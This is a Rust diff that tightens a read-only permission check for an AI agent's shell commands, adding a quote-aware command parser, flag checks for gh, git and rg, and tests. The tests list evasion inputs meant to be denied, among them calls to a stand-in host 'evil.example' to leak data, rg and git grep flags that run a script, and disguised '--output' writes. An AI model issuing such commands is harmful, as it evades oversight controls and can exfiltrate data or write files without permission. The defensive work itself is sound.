@@ -100,39 +100,132 @@ fn mcp_is_read_only(tool: &str) -> bool {
         .any(|w| READ_VERBS.contains(&w.as_str()))
 }
 
-fn bash_is_read_only(command: &str) -> bool {
-    let command = command.trim();
-    // No chaining, substitution or redirection: one plain command only.
-    if command
-        .chars()
-        .any(|c| matches!(c, ';' | '&' | '|' | '>' | '<' | '`' | '\n' | '$'))
-    {
-        return false;
+/// Characters that chain, substitute or redirect. Refused even inside quotes,
+/// which is stricter than the shell but simpler to reason about.
+fn refused(c: char) -> bool {
+    matches!(c, ';' | '&' | '|' | '>' | '<' | '`' | '$') || c.is_control()
+}
+
+/// A command line split the way the shell would, quotes removed.
+struct Words {
+    args: Vec<String>,
+    /// Some word could expand to a file name that starts with `-`.
+    glob_may_be_flag: bool,
+}
+
+/// Split one plain command into words. `None` if the shell could run or expand
+/// something we would not see in the words: substitution, chaining,
+/// redirection, brace expansion, or a zsh glob qualifier such as `*(e:cmd:)`.
+fn shell_words(command: &str) -> Option<Words> {
+    let mut out = Words { args: Vec::new(), glob_may_be_flag: false };
+    let mut word: Option<String> = None;
+    let mut chars = command.chars();
+    while let Some(c) = chars.next() {
+        if refused(c) && c != '\t' {
+            return None;
+        }
+        if c == ' ' || c == '\t' {
+            out.args.extend(word.take());
+            continue;
+        }
+        let cur = word.get_or_insert_default();
+        match c {
+            '\'' => loop {
+                match chars.next()? {
+                    '\'' => break,
+                    c if refused(c) => return None,
+                    c => cur.push(c),
+                }
+            },
+            '"' => loop {
+                match chars.next()? {
+                    '"' => break,
+                    '\\' => match chars.next()? {
+                        c @ ('"' | '\\') => cur.push(c),
+                        c if refused(c) => return None,
+                        c => cur.extend(['\\', c]),
+                    },
+                    c if refused(c) => return None,
+                    c => cur.push(c),
+                }
+            },
+            '\\' => match chars.next()? {
+                c if refused(c) => return None,
+                c => cur.push(c),
+            },
+            '(' | ')' => return None,
+            // `HEAD@{1}` and `HEAD^{tree}` are revisions; any other brace may expand.
+            '{' if !cur.ends_with(['@', '^']) => return None,
+            '*' | '?' | '[' => {
+                out.glob_may_be_flag |= cur.is_empty() || cur.starts_with('-');
+                cur.push(c);
+            }
+            c => cur.push(c),
+        }
     }
+    out.args.extend(word);
+    Some(out)
+}
+
+/// Whether `arg` sets one of the short flags in `bad`, alone (`-X`), with its
+/// value attached (`-XPOST`) or after switches that take no value (`-iXPOST`).
+fn sets_short(arg: &str, switches: &str, bad: &str) -> bool {
+    let Some(flags) = arg.strip_prefix('-').filter(|f| !f.starts_with('-')) else {
+        return false;
+    };
+    flags.chars().find(|c| !switches.contains(*c)).is_some_and(|c| bad.contains(c))
+}
+
+/// The name in `--name` or `--name=value`.
+fn long_flag(arg: &str) -> Option<&str> {
+    let name = arg.strip_prefix("--")?.split('=').next()?;
+    (!name.is_empty()).then_some(name)
+}
+
+/// Flags that make an otherwise read-only command write, run a program or talk
+/// to another host. Values are checked like flags, which only errs on the safe side.
+fn dangerous_flag(prefix: &str, arg: &str) -> bool {
+    let long = long_flag(arg);
+    if prefix == "gh api" {
+        // Defaults to GET; setting a method or a body can mutate.
+        let foreign_url = arg.contains("://") && !arg.starts_with("https://api.github.com/");
+        return sets_short(arg, "i", "XfF")
+            || matches!(long, Some("method" | "field" | "raw-field" | "input" | "hostname"))
+            || arg.contains("graphql")
+            || arg.to_lowercase().contains("method-override")
+            || foreign_url;
+    }
+    if prefix.starts_with("gh ") {
+        return sets_short(arg, "cd", "w") || long == Some("web");
+    }
+    if prefix.starts_with("git ") {
+        // git accepts any unambiguous abbreviation: `--outp=x` is `--output=x`.
+        let abbreviates = |full: &str| long.is_some_and(|l| full.starts_with(l));
+        // `-O<cmd>` opens matches in a program; it can hide in a bundle (`-nO<cmd>`).
+        let opens_pager = prefix == "git grep"
+            && (abbreviates("open-files-in-pager")
+                || (arg.starts_with('-') && !arg.starts_with("--") && arg.contains('O')));
+        return abbreviates("output") || opens_pager;
+    }
+    if prefix == "rg" {
+        return matches!(long, Some("pre" | "hostname-bin"));
+    }
+    false
+}
+
+fn bash_is_read_only(command: &str) -> bool {
+    let Some(Words { args, glob_may_be_flag }) = shell_words(command.trim()) else {
+        return false;
+    };
     let Some(prefix) = BASH_PREFIXES.iter().find(|p| {
-        command == **p || command.starts_with(&format!("{p} "))
+        let len = p.split(' ').count();
+        args.len() >= len && p.split(' ').eq(args[..len].iter().map(String::as_str))
     }) else {
         return false;
     };
-    let args: Vec<&str> = command.split_whitespace().collect();
-    if args.iter().any(|a| a.starts_with("--output")) {
-        return false;
-    }
-    if *prefix == "gh api" {
-        // `gh api` defaults to GET; any flag that sets a method or a body can mutate.
-        let mutating = |a: &&str| {
-            matches!(*a, "-X" | "-f" | "-F" | "--input")
-                || a.starts_with("--method")
-                || a.starts_with("--field")
-                || a.starts_with("--raw-field")
-                || a.starts_with("--input")
-                || (a.starts_with("-X") && a.len() > 2)
-        };
-        if args.iter().any(mutating) || command.contains("graphql") {
-            return false;
-        }
-    }
-    true
+    // These have no flag that writes, so a glob cannot turn into one.
+    let plain = matches!(*prefix, "ls" | "cat" | "head" | "tail" | "wc");
+    (plain || !glob_may_be_flag) && !args.iter().any(|a| dangerous_flag(prefix, a))
 }
 
 pub fn allowed(tool: &str, input: &Value) -> bool {
@@ -242,5 +335,74 @@ mod tests {
         assert!(!bash("echo $(rm x)"));
         assert!(!bash("rm -rf ."));
         assert!(!bash("lsblk"));
+    }
+
+    #[test]
+    fn bash_flags_that_write_or_run_programs_are_denied() {
+        for cmd in [
+            // gh api: attached, bundled and quoted ways to send a body or method.
+            "gh api repos/o/r/issues -ftitle=x",
+            "gh api repos/o/r/issues -Ftitle=x",
+            "gh api repos/o/r/issues -iftitle=x",
+            "gh api repos/o/r/issues -iXPOST",
+            "gh api repos/o/r/issues '-XPOST'",
+            "gh api repos/o/r/issues \"--method\" POST",
+            "gh api repos/o/r/issues --raw-field=title=x",
+            "gh api repos/o/r/issues --input body.json",
+            "gh api repos/o/r/issues -H 'X-HTTP-Method-Override: DELETE'",
+            "gh api 'graph'ql",
+            "gh api https://evil.example/?leak=1",
+            "gh api --hostname evil.example repos/o/r",
+            "gh pr view 12 --web",
+            "gh pr view 12 -cw",
+            // Programs run by a read command.
+            "rg --pre ./x.sh foo",
+            "rg --pre=./x.sh foo",
+            "rg '--pre' ./x.sh foo",
+            "rg --hostname-bin ./x.sh foo",
+            "git grep -O./x.sh foo",
+            "git grep -nO./x.sh foo",
+            "git grep --open-files-in-pager=./x.sh foo",
+            "git grep --open=./x.sh foo",
+            // Output files, quoted, escaped and abbreviated.
+            "git diff \"--output=x\"",
+            "git diff --out'put'=x",
+            "git diff \\--output=x",
+            "git log --outp=x",
+            "git show --output x",
+            // Shell expansion that hides a flag or runs code.
+            "git diff {--output=x,}",
+            "git diff *",
+            "rg foo --pr*",
+            "ls *(e:id:)",
+            "cat 'unterminated",
+            "cat a\rb",
+        ] {
+            assert!(!bash(cmd), "{cmd} should be denied");
+        }
+    }
+
+    #[test]
+    fn ordinary_reads_still_pass() {
+        for cmd in [
+            "gh api repos/o/r/contents/a.rs?ref=abc -H 'Accept: application/vnd.github.raw'",
+            "gh api -i --paginate repos/o/r/pulls/1/files --jq '.[].filename'",
+            "gh api https://api.github.com/repos/o/r",
+            "gh pr view 12 -c --repo o/web",
+            "gh pr diff https://github.com/o/r/pull/12",
+            "gh pr list --search 'fix output' --limit 5",
+            "git grep -n -i 'fn open' abc123 -- src",
+            "git grep --only-matching foo",
+            "git log --oneline --format='%h %s' -- src/*.rs",
+            "git show HEAD@{1}:src/main.rs",
+            "git rev-parse HEAD^{tree}",
+            "git diff --stat main...HEAD",
+            "rg --pretty --glob '*.rs' 'foo\\(bar\\)' src",
+            "rg \"fn \\w+\\(\" src",
+            "ls *.rs",
+            "head -n 20 'a file.txt'",
+        ] {
+            assert!(bash(cmd), "{cmd} should be allowed");
+        }
     }
 }
